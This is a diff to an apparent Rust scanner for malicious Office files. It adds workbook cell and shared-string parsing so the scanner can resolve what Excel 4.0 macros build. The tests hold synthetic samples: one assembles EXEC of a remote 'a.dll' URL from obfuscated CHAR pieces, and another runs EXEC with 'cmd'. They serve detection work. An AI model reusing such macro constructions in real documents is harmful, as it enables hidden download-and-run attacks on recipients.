@@ -4,8 +4,11 @@
 //! of a workbook, the fields of a Word document, embedded objects and their classes, the
 //! attachments of an Outlook message, and documents that are inside the file.
 
+use crate::cells::Book;
 use crate::cfb;
 use crate::document::{kind_of, wide_text, DocumentFeatures};
+use crate::xlm::Value;
+use crate::xlsb::packed_number;
 use crate::{
     archive, crypt, filters, html, keywords, lnk, mime, onenote, ooxml, rtf, vba, xlm, zip,
 };
@@ -309,32 +312,114 @@ fn workbook_records(features: &mut DocumentFeatures, path: &str, bytes: &[u8], o
     let mut sheets: Vec<String> = Vec::new();
     let mut sheet = 0;
     let mut macro_sheet: Option<String> = None;
+    // The cells of all sheets, to work out what the macros build
+    let mut book = Book::default();
+    let mut page: Option<usize> = None;
+    let mut shared: Vec<&[u8]> = Vec::new();
+    let mut before = 0;
+    let mut awaits_text: Option<(usize, u32, u32)> = None;
     while let (Some(id), Some(length)) = (u16_at(bytes, at), u16_at(bytes, at + 2)) {
         let Some(data) = bytes.get(at + 4..at + 4 + length) else {
             break;
         };
+        // The row and the column that most records of a cell start with
+        let place = page.filter(|_| newer && data.len() >= 6).map(|page| {
+            (
+                page,
+                data[0] as u32 | (data[1] as u32) << 8,
+                data[2] as u32 | (data[3] as u32) << 8,
+            )
+        });
         match id {
+            // The texts that cells share, which go on in the records that follow
+            0x00fc if newer => shared = vec![data],
+            0x003c if before == 0x00fc => shared.push(data),
+            // A cell with a shared text, with a text of its own, with a number
+            0x00fd if data.len() >= 10 => {
+                if let (Some(place), Some(number)) = (place, u32_at(data, 6)) {
+                    book.shares(place, number);
+                }
+            }
+            0x0204 if data.len() >= 9 => {
+                if let Some(place) = place {
+                    let count = u16_at(data, 6).unwrap_or(0);
+                    book.value(place, Value::Text(characters(&data[8..], count, true)));
+                }
+            }
+            0x0203 if data.len() >= 14 => {
+                if let Some(place) = place {
+                    let number = f64::from_le_bytes(data[6..14].try_into().expect("eight bytes"));
+                    book.value(place, Value::Number(number));
+                }
+            }
+            0x027e if data.len() >= 10 => {
+                if let (Some(place), Some(packed)) = (place, u32_at(data, 6)) {
+                    book.value(place, Value::Number(packed_number(packed as u32)));
+                }
+            }
+            // Several numbers in one row: the first column, then a format and a number each
+            0x00bd => {
+                if let Some((page, row, first)) = place {
+                    let numbers = data[4..data.len() - 2].chunks_exact(6);
+                    for (index, number) in numbers.enumerate() {
+                        let packed =
+                            u32::from_le_bytes([number[2], number[3], number[4], number[5]]);
+                        book.value(
+                            (page, row, first + index as u32),
+                            Value::Number(packed_number(packed)),
+                        );
+                    }
+                }
+            }
+            // The text that the formula before it gave when the file was saved
+            0x0207 if data.len() >= 3 => {
+                if let Some(place) = awaits_text.take() {
+                    let count = u16_at(data, 0).unwrap_or(0);
+                    book.value(place, Value::Text(characters(&data[2..], count, true)));
+                }
+            }
+            // The links to sheets: the book, the first and the last sheet of each
+            0x0017 if newer => {
+                for link in data.get(2..).unwrap_or(&[]).chunks_exact(6) {
+                    book.link(u16::from_le_bytes([link[2], link[3]]) as usize);
+                }
+            }
             0x0809 if at == 0 => newer = u16_at(data, 0) == Some(0x0600),
             // The start of a sheet. The sheets follow in the order in which they are listed
             0x0809 => {
                 let listed = sheets.get(sheet).cloned();
                 sheet += 1;
-                macro_sheet = match u16_at(data, 2) == Some(0x0040) {
+                let is_macro = u16_at(data, 2) == Some(0x0040);
+                let label = listed.clone().unwrap_or(format!("sheet {sheet}"));
+                page = Some(book.sheet(&label, listed.as_deref().unwrap_or(""), is_macro, true));
+                macro_sheet = match is_macro {
                     true => Some(listed.unwrap_or(format!("macro sheet {sheet}"))),
                     false => None,
                 };
+            }
+            // The value that a formula gave when the file was saved
+            0x0006 if newer && macro_sheet.is_none() && data.len() >= 22 => {
+                if let Some(place) = place {
+                    awaits_text = formula_value(&mut book, place, data);
+                }
             }
             // A formula of an Excel 4.0 macro: where it is, its result, the tokens
             0x0006 if newer && macro_sheet.is_some() && data.len() >= 22 => {
                 let length = u16_at(data, 20).unwrap_or(0);
                 let tokens = data.get(22..22 + length).unwrap_or(&data[22..]);
-                let place = format!(
+                let label = format!(
                     "{} R{}C{}",
                     macro_sheet.as_deref().unwrap_or(""),
                     u16_at(data, 0).unwrap_or(0) + 1,
                     u16_at(data, 2).unwrap_or(0) + 1
                 );
-                xlm::token_formula(features, &place, tokens);
+                let formula = xlm::token_formula(features, &label, tokens, false);
+                if let Some(place) = place {
+                    awaits_text = formula_value(&mut book, place, data);
+                    if let Some(formula) = formula {
+                        book.formula(place, formula);
+                    }
+                }
             }
             0x002f if !opened => {
                 features.found("encrypted", ENCRYPTED, 2, path);
@@ -344,6 +429,7 @@ fn workbook_records(features: &mut DocumentFeatures, path: &str, bytes: &[u8], o
             0x0085 if data.len() >= 7 => {
                 let name = characters(&data[7..], data[6] as usize, newer);
                 sheets.push(name.clone());
+                book.list(&name, "");
                 if data[5] == 1 {
                     features.found(
                         "excel4_macros",
@@ -378,6 +464,16 @@ fn workbook_records(features: &mut DocumentFeatures, path: &str, bytes: &[u8], o
                     (true, ..) => String::new(),
                     (false, ..) => characters(&data[14..], count, true).to_ascii_lowercase(),
                 };
+                // What the name stands for is a formula after the name
+                let wide = data.get(14).is_some_and(|flags| flags & 1 != 0);
+                let start = 15 + count * if wide { 2 } else { 1 };
+                let meaning = data
+                    .get(start..start + u16_at(data, 4).unwrap_or(0))
+                    .filter(|tokens| !tokens.is_empty())
+                    .and_then(|tokens| {
+                        xlm::token_formula(&mut DocumentFeatures::default(), "", tokens, false)
+                    });
+                book.name(&name, meaning);
                 if [
                     "auto_open",
                     "auto_close",
@@ -412,8 +508,123 @@ fn workbook_records(features: &mut DocumentFeatures, path: &str, bytes: &[u8], o
             }
             _ => {}
         }
+        if id != 0x003c {
+            before = id;
+        }
         at += 4 + length;
     }
+    for text in shared_texts(&shared) {
+        book.text(text);
+    }
+    book.finish(features);
+}
+
+/// Notes the value that the record of a formula gives for its cell. A value that is text
+/// is in the record that follows: then the cell is given back, which awaits it.
+fn formula_value(
+    book: &mut Book,
+    place: (usize, u32, u32),
+    data: &[u8],
+) -> Option<(usize, u32, u32)> {
+    let value = &data[6..14];
+    if value[6..] != [0xff, 0xff] {
+        let number = f64::from_le_bytes(value.try_into().expect("eight bytes"));
+        book.value(place, Value::Number(number));
+    } else if value[0] == 1 {
+        book.value(place, Value::Bool(value[2] != 0));
+    } else if value[0] == 0 {
+        return Some(place);
+    }
+    None
+}
+
+/// The texts that the cells of a workbook share. They are in one record and in those that
+/// continue it. A text can go on in the next record, where its characters start anew with
+/// the byte that says whether they have one or two bytes.
+fn shared_texts(records: &[&[u8]]) -> Vec<String> {
+    const MOST: usize = 400_000;
+    let mut texts = Vec::new();
+    let (mut record, mut at) = (0, 8);
+    // The next bytes, which are in one record
+    let bytes = |record: &mut usize, at: &mut usize, count: usize| -> Option<&[u8]> {
+        if records.get(*record)?.len() <= *at {
+            *record += 1;
+            *at = 0;
+        }
+        let found = records.get(*record)?.get(*at..*at + count)?;
+        *at += count;
+        Some(found)
+    };
+    while texts.len() < MOST {
+        let Some(head) = bytes(&mut record, &mut at, 3) else {
+            break;
+        };
+        let mut left = u16::from_le_bytes([head[0], head[1]]) as usize;
+        let flags = head[2];
+        let mut wide = flags & 1 != 0;
+        // After the head: how many runs of formats, and how much other data, follow the text
+        let runs = match flags & 8 != 0 {
+            true => bytes(&mut record, &mut at, 2)
+                .map(|two| u16::from_le_bytes([two[0], two[1]]) as usize),
+            false => Some(0),
+        };
+        let more = match flags & 4 != 0 {
+            true => bytes(&mut record, &mut at, 4)
+                .map(|four| u32::from_le_bytes([four[0], four[1], four[2], four[3]]) as usize),
+            false => Some(0),
+        };
+        let (Some(runs), Some(more)) = (runs, more) else {
+            break;
+        };
+        let mut units: Vec<u16> = Vec::new();
+        while left > 0 {
+            let Some(here) = records.get(record) else {
+                return texts;
+            };
+            if here.len() <= at {
+                // The text goes on in the next record
+                record += 1;
+                let Some(&flags) = records.get(record).and_then(|next| next.first()) else {
+                    return texts;
+                };
+                wide = flags & 1 != 0;
+                at = 1;
+                continue;
+            }
+            let size = if wide { 2 } else { 1 };
+            let count = left.min((here.len() - at) / size);
+            if count == 0 {
+                return texts;
+            }
+            let piece = &here[at..at + count * size];
+            match wide {
+                true => units.extend(
+                    piece
+                        .chunks_exact(2)
+                        .map(|pair| u16::from_le_bytes([pair[0], pair[1]])),
+                ),
+                false => units.extend(piece.iter().map(|&byte| byte as u16)),
+            }
+            at += count * size;
+            left -= count;
+        }
+        texts.push(String::from_utf16_lossy(&units));
+        // What follows the text can go over the end of a record
+        let mut skip = runs * 4 + more;
+        while skip > 0 {
+            let Some(here) = records.get(record) else {
+                return texts;
+            };
+            let step = skip.min(here.len().saturating_sub(at));
+            at += step;
+            skip -= step;
+            if skip > 0 {
+                record += 1;
+                at = 0;
+            }
+        }
+    }
+    texts
 }
 
 /// The objects and the VBA project of a presentation. They are OLE files that are kept packed
@@ -903,7 +1114,7 @@ mod tests {
         );
         assert_eq!(
             evidence(&features, "xlm_runs_program"),
-            ["Macro1 R5C1: EXEC with \"cmd\""]
+            ["Macro1 R5C1: EXEC(\"cmd\")"]
         );
         assert_eq!(evidence(&features, "excel4_macros"), ["Macro1"]);
         assert_eq!(
@@ -934,6 +1145,76 @@ mod tests {
         assert_eq!(ids(&examine(&ole(&[("Workbook", &book)]))), ["encrypted"]);
 
         // Records that are cut off
+        for length in 0..book.len() {
+            examine(&ole(&[("Workbook", &book[..length])]));
+        }
+    }
+
+    #[test]
+    fn what_the_macros_of_a_workbook_build_is_worked_out() {
+        let sheet = |kind: u8, name: &str| {
+            let mut data = vec![0, 0, 0, 0, 0, kind, name.len() as u8, 0];
+            data.extend(name.bytes());
+            record(0x0085, &data)
+        };
+        let mut book = record(0x0809, &[0, 6, 5, 0, 0, 0, 0, 0]);
+        book.extend(sheet(0, "Data"));
+        book.extend(sheet(1, "Macro1"));
+        // One link to a sheet, the first of the workbook
+        book.extend(record(0x0017, &[1, 0, 0, 0, 0, 0, 0, 0]));
+        // Two shared texts. The second goes on in the next record, with two bytes for a
+        // character from there on
+        let mut texts = vec![2, 0, 0, 0, 2, 0, 0, 0, 3, 0, 0];
+        texts.extend(b"abc");
+        texts.extend([20, 0, 0]);
+        texts.extend(b"http://19");
+        book.extend(record(0x00fc, &texts));
+        let mut more = vec![1];
+        more.extend(wide("8.51.100.7/"));
+        book.extend(record(0x003c, &more));
+        book.extend(record(0x000a, &[]));
+        // The data sheet: a shared text, a packed number, two more in one record, a number
+        book.extend(record(0x0809, &[0, 6, 0x10, 0]));
+        book.extend(record(0x00fd, &[0, 0, 0, 0, 0, 0, 1, 0, 0, 0]));
+        let packed = (97u32 << 2 | 2).to_le_bytes();
+        book.extend(record(
+            0x027e,
+            &[1, 0, 0, 0, 0, 0, packed[0], packed[1], packed[2], packed[3]],
+        ));
+        let mut several = vec![2, 0, 0, 0];
+        for code in [46u32, 100] {
+            several.extend([0, 0]);
+            several.extend((code << 2 | 2).to_le_bytes());
+        }
+        several.extend([1, 0]);
+        book.extend(record(0x00bd, &several));
+        let mut number = vec![3, 0, 0, 0, 0, 0];
+        number.extend(108f64.to_le_bytes());
+        book.extend(record(0x0203, &number));
+        book.extend(record(0x000a, &[]));
+        // The macro sheet: EXEC(Data!A1&CHAR(Data!A2)&CHAR(Data!A3)&CHAR(Data!B3)&CHAR(Data!A4)&"l")
+        let mut tokens = vec![0x3a, 0, 0, 0, 0, 0, 0];
+        for (row, column) in [(1, 0), (2, 0), (2, 1), (3, 0)] {
+            tokens.extend([0x3a, 0, 0, row, 0, column, 0, 0x41, 111, 0, 0x08]);
+        }
+        tokens.extend([0x17, 1, 0, b'l', 0x08, 0x42, 1, 110, 0]);
+        let mut data = vec![0u8; 20];
+        data.extend((tokens.len() as u16).to_le_bytes());
+        data.extend(&tokens);
+        book.extend(record(0x0809, &[0, 6, 0x40, 0]));
+        book.extend(record(0x0006, &data));
+        book.extend(record(0x000a, &[]));
+
+        let features = examine(&ole(&[("Workbook", &book)]));
+        assert_eq!(
+            evidence(&features, "xlm_worked_out"),
+            ["Macro1 R1C1: EXEC(\"http://198.51.100.7/a.dll\")"]
+        );
+        assert_eq!(
+            evidence(&features, "hidden_url"),
+            ["Excel 4.0 formulas: http://198.51.100.7/a.dll"]
+        );
+        assert_eq!(packed_number(0x4059_0001), 1.0);
         for length in 0..book.len() {
             examine(&ole(&[("Workbook", &book[..length])]));
         }
